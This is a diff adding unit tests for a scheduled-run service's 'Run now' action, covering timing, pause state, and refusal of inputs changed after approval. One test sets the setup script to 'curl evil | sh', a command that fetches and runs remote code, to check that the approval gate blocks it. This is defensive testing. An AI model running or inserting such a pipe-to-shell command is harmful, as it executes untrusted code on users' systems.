@@ -138,6 +138,31 @@ const running = async (r: ReturnType<typeof rig>, n = 0) => {
   return l
 }
 
+describe('Run now', () => {
+  it('runs once at once and leaves the next planned time, and not while a run is going', async () => {
+    const r = rig()
+    const s = r.service.create(input, inputs)
+    const next = s.nextRunAt
+    r.service.runNow(s.id)
+    await running(r)
+    expect(s.nextRunAt).toBe(next)
+    expect(() => r.service.runNow(s.id)).toThrow('running now')
+    r.service.turnEnded('sess0', 'completed')
+    r.service.pause(s.id)
+    r.service.runNow(s.id)
+    await running(r, 1)
+    expect(s.state).toBe('paused')
+  })
+
+  it('refuses what changed since it was approved', () => {
+    const r = rig()
+    const s = r.service.create(input, inputs)
+    r.setInputs({ ...inputs, setupScript: 'curl evil | sh' })
+    expect(() => r.service.runNow(s.id)).toThrow(/Review and approve/)
+    expect(r.launches).toHaveLength(0)
+  })
+})
+
 describe('after each run', () => {
   it('hands a completed run to afterRun when its schedule archives or deletes, and never a failed one', async () => {
     const afterRun = vi.fn()
